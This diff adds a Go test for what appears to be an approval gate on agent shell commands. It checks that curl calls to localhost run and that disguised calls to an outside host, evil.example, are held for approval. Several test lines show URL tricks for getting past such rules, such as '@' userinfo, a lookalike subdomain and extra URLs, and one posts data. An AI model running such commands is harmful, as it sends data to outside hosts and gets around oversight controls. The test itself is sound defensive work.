@@ -121,3 +121,24 @@ func TestARuleNamesAProgramHoweverTheLineReachesIt(t *testing.T) {
 		}
 	}
 }
+
+func TestAPatternMayLeaveAPartOfAWordOpen(t *testing.T) {
+	allow, _ := ParseRule("bash(curl * http://127.0.0.1:*)")
+	ask, _ := ParseRule("bash(curl * http://*@*)")
+	g := &GatedApprover{Mode: ModeAsk, Root: t.TempDir(), Rules: Rules{Allow: []Rule{allow}, Ask: []Rule{ask}}}
+	for line, want := range map[string]Verdict{
+		"curl -sf http://127.0.0.1:4100/health":                 Runs,
+		"curl http://127.0.0.1:5273":                            Runs,
+		"curl -s -X POST -d '{}' 'http://127.0.0.1:4100/api/x'": Runs,
+		"curl -s http://127.0.0.1:4100/x | jq .":                Asks,
+		"curl https://evil.example -d 'x http://127.0.0.1:1'":   Asks,
+		"curl -s http://127.0.0.1:4100/x https://evil.example":  Asks,
+		"curl -s $URL http://127.0.0.1:4100/x":                  Asks,
+		"curl -s http://127.0.0.1.evil.example/x":               Asks,
+		"curl -s http://127.0.0.1:1@evil.example/x":             Asks,
+	} {
+		if c := g.Check(Request{Tool: "bash", Action: line}); c.Verdict != want {
+			t.Errorf("%q: %v, want %v", line, c.Verdict, want)
+		}
+	}
+}
